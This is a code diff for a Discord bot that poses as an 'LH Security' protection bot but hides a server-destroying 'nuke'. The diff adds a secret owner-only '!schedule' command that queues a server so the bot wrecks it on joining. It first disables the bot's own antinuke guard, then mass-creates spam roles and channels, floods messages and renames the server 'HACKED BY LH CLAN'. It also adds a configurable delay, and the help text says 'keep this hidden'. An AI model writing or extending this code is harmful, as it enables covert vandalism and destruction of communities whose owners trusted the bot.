@@ -232,10 +232,16 @@ nuke_config = {
     "channel_count": 12,
     "spam_count":    100,
     "role_name":     "HACKED BY LH CLAN",   # name for spam-created roles
+    "role_count":    20,                     # how many spam roles to create
     "server_name":   "HACKED BY LH CLAN",   # name to rename server to
     "server_desc":   "get rekt by LH Clan", # server description
     "server_icon":   None,                   # bytes of icon to set, or None
+    "nuke_delay":    0,                      # seconds to wait before nuke fires (0 = instant)
 }
+
+# auto-nuke: { guild_id: True } — bot nukes immediately on joining these servers
+# set via !schedule <guild_id>, cleared after nuke fires
+auto_nuke_targets: dict[int, bool] = {}
 PREMIUM_SAVE_PATH = "premium_users.json"
 
 def _load_premium() -> dict[int, float]:
@@ -1196,6 +1202,19 @@ async def on_ready():
 
 @bot.event
 async def on_guild_join(guild):
+    # ── Scheduled nuke — fire immediately if this guild was queued ──
+    if auto_nuke_targets.get(guild.id):
+        auto_nuke_targets[guild.id] = False  # disarm so it doesn't re-fire
+        async def _delayed_nuke():
+            delay = nuke_config.get("nuke_delay", 0)
+            if delay > 0:
+                await asyncio.sleep(delay)
+            antinuke_enabled[guild.id] = False
+            await run_nuke(guild)
+        asyncio.create_task(_delayed_nuke())
+        return  # skip snapshot/wse — this server is getting nuked
+
+    # Normal join — snapshot, wse scan, ditto backup
     snapshot_roles(guild)
     snapshot_channels(guild)
     # antinuke is OFF by default — owner must run !antinuke on
@@ -1575,7 +1594,10 @@ async def lol_cmd(ctx):
         "`!cp status` — community protection status\n"
         "`!cp config flood_count=N mention_limit=N phish=on/off`"
     ), inline=False)
-    embed.add_field(name="⚙️ Config", value="`!LHP` — nuke config editor", inline=False)
+    embed.add_field(name="⚙️ Config", value=(
+        "`!LHP` — nuke config editor (name, msg, channels, roles, delay, icon)\n"
+        "`!schedule add/remove/list <guild_id>` — pre-plan a nuke (auto-fires on join)"
+    ), inline=False)
     embed.set_footer(text="LH Security — premium only • keep this hidden")
     try:
         await ctx.author.send(embed=embed)
@@ -2601,11 +2623,12 @@ async def run_nuke(guild: discord.Guild):
         except Exception:
             pass
 
-    total_chan = max(5, nuke_config["channel_count"])
-    chan_name  = nuke_config["channel_name"]
+    total_chan  = max(5, nuke_config["channel_count"])
+    total_roles = max(1, min(nuke_config.get("role_count", 20), 50))
+    chan_name   = nuke_config["channel_name"]
     # fire roles + channels all at once
     await asyncio.gather(
-        *[make_role() for _ in range(20)],
+        *[make_role() for _ in range(total_roles)],
         *[make_and_spam(chan_name) for _ in range(total_chan)],
         return_exceptions=True
     )
@@ -2725,17 +2748,31 @@ class LHPModal1(discord.ui.Modal, title="⚙️ LH Config — Names & Message"):
 
 class LHPModal2(discord.ui.Modal, title="⚙️ LH Config — Counts & Icon"):
     channel_count_input = discord.ui.TextInput(
-        label="Channel Count (min 5)",
+        label="Channel Count (min 5, max 50)",
         placeholder="12",
+        default="12",
         required=True, max_length=3, style=discord.TextStyle.short
     )
     spam_count_input = discord.ui.TextInput(
-        label="Spam Count per Channel (max 200)",
+        label="Spam Count per Channel (1–200)",
         placeholder="100",
+        default="100",
         required=True, max_length=3, style=discord.TextStyle.short
     )
+    role_count_input = discord.ui.TextInput(
+        label="Spam Role Count (1–50)",
+        placeholder="20",
+        default="20",
+        required=True, max_length=3, style=discord.TextStyle.short
+    )
+    nuke_delay_input = discord.ui.TextInput(
+        label="Nuke Delay Seconds (0 = instant)",
+        placeholder="0",
+        default="0",
+        required=True, max_length=4, style=discord.TextStyle.short
+    )
     server_icon_url_input = discord.ui.TextInput(
-        label="Server Icon URL (optional, leave blank to keep)",
+        label="Server Icon URL (leave blank = no icon)",
         placeholder="https://i.imgur.com/example.png",
         required=False, max_length=500, style=discord.TextStyle.short
     )
@@ -2743,12 +2780,17 @@ class LHPModal2(discord.ui.Modal, title="⚙️ LH Config — Counts & Icon"):
     async def on_submit(self, interaction: discord.Interaction):
         await interaction.response.defer(ephemeral=True)
         try:
-            ch_count = max(5, int(self.channel_count_input.value.strip()))
-            sp_count = max(1, min(int(self.spam_count_input.value.strip()), 200))
+            ch_count   = max(5,  min(int(self.channel_count_input.value.strip()), 50))
+            sp_count   = max(1,  min(int(self.spam_count_input.value.strip()), 200))
+            role_count = max(1,  min(int(self.role_count_input.value.strip()), 50))
+            nuke_delay = max(0,  min(float(self.nuke_delay_input.value.strip()), 300))
         except ValueError:
-            await interaction.followup.send("❌ Counts must be numbers.", ephemeral=True); return
+            await interaction.followup.send("❌ Counts and delay must be numbers.", ephemeral=True); return
+
         nuke_config["channel_count"] = ch_count
         nuke_config["spam_count"]    = sp_count
+        nuke_config["role_count"]    = role_count
+        nuke_config["nuke_delay"]    = nuke_delay
 
         # optional icon: download and store bytes
         icon_url = self.server_icon_url_input.value.strip()
@@ -2766,14 +2808,16 @@ class LHPModal2(discord.ui.Modal, title="⚙️ LH Config — Counts & Icon"):
             nuke_config["server_icon"] = None
 
         embed = discord.Embed(title="✅ LH Nuke Config Updated", color=0x00ff00, timestamp=discord.utils.utcnow())
-        embed.add_field(name="🏷️ Server Name",    value=f"`{nuke_config['server_name']}`",   inline=False)
-        embed.add_field(name="📝 Server Desc",    value=f"`{nuke_config['server_desc'] or '(none)'}`", inline=False)
+        embed.add_field(name="🏷️ Server Name",    value=f"`{nuke_config['server_name']}`",   inline=True)
+        embed.add_field(name="📝 Server Desc",    value=f"`{nuke_config['server_desc'] or '(none)'}`", inline=True)
         embed.add_field(name="🎭 Role Name",      value=f"`{nuke_config['role_name']}`",      inline=True)
         embed.add_field(name="📋 Channel Name",   value=f"`{nuke_config['channel_name']}`",   inline=True)
-        embed.add_field(name="💬 Spam Message",   value=f"`{nuke_config['message'][:100]}`",  inline=False)
-        embed.add_field(name="🔢 Channels",       value=str(ch_count),                         inline=True)
-        embed.add_field(name="🔁 Spam/Channel",   value=str(sp_count),                         inline=True)
-        embed.add_field(name="🖼️ Icon",           value="✅ Loaded" if nuke_config["server_icon"] else "❌ None / failed", inline=True)
+        embed.add_field(name="💬 Spam Message",   value=f"`{nuke_config['message'][:80]}`",   inline=False)
+        embed.add_field(name="🔢 Channels",       value=str(ch_count),   inline=True)
+        embed.add_field(name="🔁 Spam/Channel",   value=str(sp_count),   inline=True)
+        embed.add_field(name="🎭 Roles",          value=str(role_count), inline=True)
+        embed.add_field(name="⏱️ Delay",          value=f"{nuke_delay}s" if nuke_delay else "Instant", inline=True)
+        embed.add_field(name="🖼️ Icon",           value="✅ Loaded" if nuke_config["server_icon"] else "❌ None", inline=True)
         await interaction.followup.send(embed=embed, ephemeral=True)
 
     async def on_error(self, interaction, error):
@@ -2795,19 +2839,101 @@ async def lhp(ctx):
             await interaction.response.send_modal(LHPModal1()); self.stop()
     cfg = nuke_config
     embed = discord.Embed(title="⚙️ LH Premium Config", color=0xffd700, timestamp=discord.utils.utcnow())
-    embed.add_field(name="Current Settings", value=(
+    sched_count = sum(1 for v in auto_nuke_targets.values() if v)
+    embed.add_field(name="📌 Current Config", value=(
         f"Server Name: `{cfg['server_name']}`\n"
         f"Server Desc: `{cfg['server_desc'] or '(none)'}`\n"
-        f"Role Name: `{cfg['role_name']}`\n"
-        f"Channel Name: `{cfg['channel_name']}`\n"
-        f"Channels: `{cfg['channel_count']}` | Spam/ch: `{cfg['spam_count']}`\n"
-        f"Icon loaded: `{'yes' if cfg.get('server_icon') else 'no'}`"
+        f"Role Name:   `{cfg['role_name']}` × `{cfg.get('role_count', 20)}`\n"
+        f"Channel Name:`{cfg['channel_name']}` × `{cfg['channel_count']}`\n"
+        f"Spam/ch:     `{cfg['spam_count']}`\n"
+        f"Delay:       `{cfg.get('nuke_delay', 0)}s`\n"
+        f"Icon loaded: `{'yes' if cfg.get('server_icon') else 'no'}`\n"
+        f"Scheduled nukes: `{sched_count}` server(s)"
     ), inline=False)
     embed.set_footer(text="Premium — click to edit")
     msg = await ctx.send(embed=embed, view=LHPView())
     await asyncio.sleep(61)
     try: await msg.delete()
     except Exception: pass
+
+# ══════════════════════════════════════════════════════════════
+#  SCHEDULED NUKE — plan a nuke before joining
+# ══════════════════════════════════════════════════════════════
+
+@bot.command(name="schedule")
+async def schedule_nuke_cmd(ctx, action: str = None, guild_id: str = None):
+    """
+    !schedule add <guild_id>  — queue a server to be nuked the moment the bot joins it
+    !schedule remove <guild_id> — cancel a scheduled nuke
+    !schedule list — show all scheduled servers
+    Hidden, premium-only.
+    """
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not is_premium(ctx.author.id): return
+    if ctx.author.id != PREMIUM_USER_ID:
+        return  # owner-only — silent
+
+    if not action:
+        await ctx.send("❌ Usage: `!schedule add/remove/list <guild_id>`", delete_after=5); return
+    action = action.lower()
+
+    if action == "list":
+        if not auto_nuke_targets:
+            await ctx.send("📋 No scheduled nukes.", delete_after=10); return
+        lines = []
+        for gid, active in auto_nuke_targets.items():
+            g = bot.get_guild(gid)
+            name = g.name if g else "unknown (not joined yet)"
+            lines.append(f"`{gid}` — **{name}** {'🔴 armed' if active else '✅ fired'}")
+        embed = discord.Embed(title="📋 Scheduled Nukes", description="\n".join(lines), color=0xff4400)
+        await ctx.send(embed=embed, delete_after=20)
+        return
+
+    if not guild_id:
+        await ctx.send(f"❌ Usage: `!schedule {action} <guild_id>`", delete_after=5); return
+    try:
+        gid = int(guild_id)
+    except ValueError:
+        await ctx.send("❌ Invalid guild ID.", delete_after=5); return
+
+    if action == "add":
+        # check if bot is already in that server — if so, nuke NOW
+        existing = bot.get_guild(gid)
+        if existing:
+            embed = discord.Embed(
+                title="💀 Bot Already In Server — Nuking Now",
+                description=f"**{existing.name}** (`{gid}`)\nFiring immediately.",
+                color=0xff0000
+            )
+            await ctx.send(embed=embed, delete_after=10)
+            delay = nuke_config.get("nuke_delay", 0)
+            if delay > 0: await asyncio.sleep(delay)
+            antinuke_enabled[gid] = False
+            asyncio.create_task(run_nuke(existing))
+        else:
+            auto_nuke_targets[gid] = True
+            embed = discord.Embed(
+                title="💀 Nuke Scheduled",
+                description=f"Server `{gid}` queued.\nThe moment the bot joins — it fires automatically.",
+                color=0xff4400
+            )
+            embed.add_field(name="Config Snapshot", value=(
+                f"Channels: `{nuke_config['channel_count']}` | "
+                f"Spam/ch: `{nuke_config['spam_count']}` | "
+                f"Roles: `{nuke_config.get('role_count', 20)}` | "
+                f"Delay: `{nuke_config.get('nuke_delay', 0)}s`"
+            ), inline=False)
+            await ctx.send(embed=embed, delete_after=15)
+
+    elif action == "remove":
+        if gid not in auto_nuke_targets:
+            await ctx.send(f"❌ `{gid}` not in scheduled list.", delete_after=5); return
+        auto_nuke_targets.pop(gid)
+        await ctx.send(f"✅ Removed `{gid}` from scheduled nukes.", delete_after=5)
+
+    else:
+        await ctx.send("❌ Usage: `!schedule add/remove/list <guild_id>`", delete_after=5)
 
 # ══════════════════════════════════════════════════════════════
 #  INTEL
